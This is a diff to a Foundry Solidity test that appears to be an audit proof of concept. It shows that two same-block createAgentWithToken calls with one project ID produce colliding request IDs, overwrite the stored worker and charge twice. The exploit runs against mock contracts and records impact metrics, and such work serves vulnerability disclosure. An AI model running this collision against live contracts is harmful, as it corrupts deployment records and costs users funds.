@@ -6,63 +6,77 @@ import "../MockERC20.sol";
 
 contract Exploit_185_L04_r1 is ExhibitHarness {
     function exploit() internal override {
-        uint256 pk = 0xA11CE;
-        address signer = vm.addr(pk);
-        address relayer = address(0xBEEF);
+        _impact("token_decimals", 18);
+        _impact("cond_specific_timing", 1);
 
-        uint256 cost = 100e18;
-        mockToken.mint(signer, 1000e18);
+        address attacker = address(0xBEEF);
+        uint256 cost = 1 ether;
 
+        // Normal protocol configuration: enable the payment token and set create-agent cost.
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), cost);
 
-        vm.startPrank(signer);
+        // Fund attacker and approve the protocol for normal fee payment.
+        mockToken.mint(attacker, 10 ether);
+        vm.prank(attacker);
         mockToken.approve(address(blueprint), type(uint256).max);
-        vm.stopPrank();
 
-        bytes32 pid = keccak256("colliding-project");
-        string memory base64Proposal = "base64-proposal";
-        string memory serverURL1 = "https://relayer.example/one";
-        string memory serverURL2 = "https://relayer.example/two";
-        address privateWorker = address(0);
+        // Register watched balances before any fee transfer occurs.
+        _victim(attacker);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        bytes32 digest1 = blueprint.getRequestDeploymentDigest(pid, base64Proposal, serverURL1);
-        (uint8 v1, bytes32 r1, bytes32 s1) = vm.sign(pk, digest1);
-        bytes memory sig1 = abi.encodePacked(r1, s1, v1);
+        bytes32 pid = keccak256("same-block-project");
+        string memory base64Proposal = "base64Proposal";
+        string memory serverURL1 = "https://server1.example";
+        string memory serverURL2 = "https://server2.example";
+        address worker1 = address(0x1111);
+        address worker2 = address(0x2222);
 
-        bytes32 digest2 = blueprint.getRequestDeploymentDigest(pid, base64Proposal, serverURL2);
-        (uint8 v2, bytes32 r2, bytes32 s2) = vm.sign(pk, digest2);
-        bytes memory sig2 = abi.encodePacked(r2, s2, v2);
+        uint256 balBefore = mockToken.balanceOf(attacker);
 
-        uint256 balBefore = mockToken.balanceOf(signer);
+        vm.startPrank(attacker);
 
-        vm.startPrank(relayer);
-        bytes32 req1 = blueprint.createAgentWithTokenWithSig(
-            pid, base64Proposal, privateWorker, serverURL1, address(mockToken), sig1
+        bytes32 requestID1 = blueprint.createAgentWithToken(
+            pid,
+            base64Proposal,
+            worker1,
+            serverURL1,
+            address(mockToken)
         );
 
-        bytes32 req2;
         bool secondSucceeded;
-        try blueprint.createAgentWithTokenWithSig(
-            pid, base64Proposal, privateWorker, serverURL2, address(mockToken), sig2
-        ) returns (bytes32 r) {
-            req2 = r;
+        bytes32 requestID2;
+
+        // Same block, same projectId, same proposal, different worker/serverURL.
+        // The claim is that the second call succeeds and overwrites the first request.
+        try blueprint.createAgentWithToken(
+            pid,
+            base64Proposal,
+            worker2,
+            serverURL2,
+            address(mockToken)
+        ) returns (bytes32 req2) {
             secondSucceeded = true;
-        } catch {}
+            requestID2 = req2;
+        } catch {
+            secondSucceeded = false;
+        }
+
         vm.stopPrank();
 
-        assertTrue(secondSucceeded, "second colliding WithSig request reverted");
-        assertEq(req1, req2, "request IDs did not collide");
+        assertTrue(secondSucceeded, "second createAgentWithToken reverted; no request overwrite");
 
-        uint256 balAfter = mockToken.balanceOf(signer);
-        assertEq(balBefore - balAfter, cost * 2, "signer did not pay twice");
+        // If both calls succeeded in the same block, the request IDs must collide.
+        assertEq(requestID1, requestID2, "request IDs did not collide");
 
-        _impact("victim_loss", cost);
-        _impact("funds_at_risk", cost);
-        _impact("locked_amount", cost);
-        _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
-        _impact("cond_victim_extra_approval", 1);
-        _impact("cond_specific_timing", 1);
+        // The second request must have overwritten the deployment status worker.
+        (, address storedWorker) = blueprint.requestDeploymentStatus(requestID1);
+        assertEq(storedWorker, worker2, "deployment status was not overwritten");
+
+        // The attacker must have paid twice for two colliding requests.
+        uint256 balAfter = mockToken.balanceOf(attacker);
+        assertEq(balBefore - balAfter, 2 * cost, "attacker did not pay twice");
     }
 }
